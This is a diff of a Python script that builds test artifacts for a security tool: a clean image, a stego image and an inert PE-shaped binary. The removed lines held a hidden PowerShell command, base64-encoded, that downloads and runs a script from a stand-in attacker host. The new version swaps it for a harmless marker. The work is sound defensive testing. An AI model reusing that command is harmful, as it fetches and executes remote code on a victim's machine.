@@ -1,69 +1,55 @@
 import os
+import struct
+
 import numpy as np
 from PIL import Image
 
-print("[*] Generating controlled test artifacts for panel defense...\n")
+print("[*] Generating controlled AegisSOC test artifacts...\n")
 
-# =====================================================================
-# VECTOR B: Media Forensics (Clean vs. Malicious Stego)
-# =====================================================================
-
-# 1. Clean Reference Image
-# Uniform color field with minimal noise -> Low Shannon entropy (< 4.0)
+# Vector B: clean, low-entropy reference image.
 clean_data = np.zeros((300, 300, 3), dtype=np.uint8)
-clean_data[:, :] = [45, 85, 125]  # Slate blue tint
-clean_img = Image.fromarray(clean_data)
-clean_img.save("clean_reference.png")
-print("[+] Created: clean_reference.png")
-print("    Expected Verdict: BENIGN MEDIA | Low Entropy (~1.0 - 3.5)\n")
+clean_data[:, :] = [45, 85, 125]
+Image.fromarray(clean_data).save("clean_reference.png")
+print("[+] clean_reference.png — expected low entropy")
 
-# 2. Malicious Steganography Image
-# High-entropy carrier + injected C2 reverse shell script in Red LSB
-width, height = 300, 300
-noise = np.random.randint(0, 256, (height, width, 3), dtype=np.uint8)
+# Vector B: deterministic LSB payload in a high-entropy carrier.
+rng = np.random.default_rng(20261212)
+noise = rng.integers(0, 256, (300, 300, 3), dtype=np.uint8)
+payload = b"AEGISSOC_DEMO_LSB_PAYLOAD::STATIC_TEST_ONLY"
+red = noise[:, :, 0].reshape(-1).astype(np.uint8)
+for bit_index in range(len(payload) * 8):
+    byte_value = payload[bit_index // 8]
+    bit_value = (byte_value >> (7 - (bit_index % 8))) & 1
+    red[bit_index] = (red[bit_index] & 0xFE) | bit_value
+noise[:, :, 0] = red.reshape((300, 300))
+Image.fromarray(noise).save("malicious_stego.png")
+print("[+] malicious_stego.png — high-entropy carrier with known LSB marker")
 
-c2_payload = (
-    "MALICIOUS_STAGE_1::cmd.exe /c powershell -nop -w hidden "
-    "-enc aWV4IChOZXctT2JqZWN0IE5ldC5XZWJDbGllbnQpLkRvd25sb2FkU3RyaW5nKCdodHRwOi8vYXR0YWNrZXIuY29tL3NoZWxsLnBzMScp"
-)
-payload_bytes = c2_payload.encode('utf-8')
+# Vector A: inert PE-shaped test fixture. It is NOT executable malware.
+# The fixture has a valid DOS header, PE signature, COFF header, and PE32
+# Optional Header magic so the format router can validate its structure.
+pe = bytearray(0x80)
+pe[:16] = b"MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00"
+pe[0x3C:0x40] = struct.pack("<I", 0x80)
+pe.extend(b"PE\x00\x00")
+pe.extend(struct.pack("<HHIIIHH", 0x014C, 3, 0, 0, 0, 0x00E0, 0x010F))
 
-# Flatten Red channel and manipulate as standard Python integers to avoid uint8 overflow
-flat_red = noise[:, :, 0].flatten().astype(np.int32)
-for byte_idx, byte_val in enumerate(payload_bytes):
-    for bit_idx in range(8):
-        bit = (byte_val >> (7 - bit_idx)) & 1
-        pos = byte_idx * 8 + bit_idx
-        if pos < len(flat_red):
-            flat_red[pos] = (flat_red[pos] & 0xFE) | bit  # 0xFE (254) clears the LSB safely
+optional_header = bytearray(0xE0)
+optional_header[0:2] = struct.pack("<H", 0x010B)  # PE32
+optional_header[2] = 14  # Linker version
+optional_header[16:20] = struct.pack("<I", 0x1000)  # AddressOfEntryPoint
+optional_header[20:24] = struct.pack("<I", 0x1000)  # BaseOfCode
+optional_header[24:28] = struct.pack("<I", 0x2000)  # BaseOfData
+optional_header[28:32] = struct.pack("<I", 0x00400000)  # ImageBase
+optional_header[32:36] = struct.pack("<I", 0x1000)  # SectionAlignment
+optional_header[36:40] = struct.pack("<I", 0x0200)  # FileAlignment
+pe.extend(optional_header)
+pe.extend(b"UPX0\x00\x00\x00\x00")
+pe.extend(rng.bytes(12_000))
+pe.extend(b"UPX1\x00\x00\x00\x00")
+pe.extend(rng.bytes(28_000))
+with open("malicious_simulated.exe", "wb") as sample_file:
+    sample_file.write(pe)
+print("[+] malicious_simulated.exe — inert PE-shaped fixture (not malware)")
 
-noise[:, :, 0] = flat_red.astype(np.uint8).reshape((height, width))
-stego_img = Image.fromarray(noise)
-stego_img.save("malicious_stego.png")
-print("[+] Created: malicious_stego.png")
-print("    Expected Verdict: MALICIOUS / STEGO EMBEDDED | Entropy > 7.5 | LSB text visible\n")
-
-
-# =====================================================================
-# VECTOR A: Executable Triage (Synthetic Packed Binary)
-# =====================================================================
-
-# Generates an unexecutable binary skeleton with valid PE headers,
-# dense opcode sections, and UPX packer tags to test CNN activations.
-pe_stream = bytearray(b"MZ\x90\x00\x03\x00\x00\x00\x04\x00\x00\x00\xff\xff\x00\x00")
-pe_stream.extend(b"\x00" * (0x3C - len(pe_stream)))
-pe_stream.extend((0x80).to_bytes(4, 'little'))  # Offset to PE Header
-pe_stream.extend(b"\x00" * (0x80 - len(pe_stream)))
-pe_stream.extend(b"PE\x00\x00\x4c\x01\x03\x00")  # 32-bit PE marker
-pe_stream.extend(b"\x00" * 32)
-pe_stream.extend(b"UPX0\x00\x00\x00\x00")         # Section header signature
-pe_stream.extend(os.urandom(12000))               # Simulated packed shellcode payload
-pe_stream.extend(b"UPX1\x00\x00\x00\x00")
-pe_stream.extend(os.urandom(28000))
-
-with open("malicious_simulated.exe", "wb") as f:
-    f.write(pe_stream)
-
-print("[+] Created: malicious_simulated.exe")
-print("    Expected Verdict: Vector A Execution | Hotspot Activation on Payload Blocks\n")
-print("[✓] All sample artifacts generated successfully.")
+print("\n[✓] Demo test artifacts generated.")
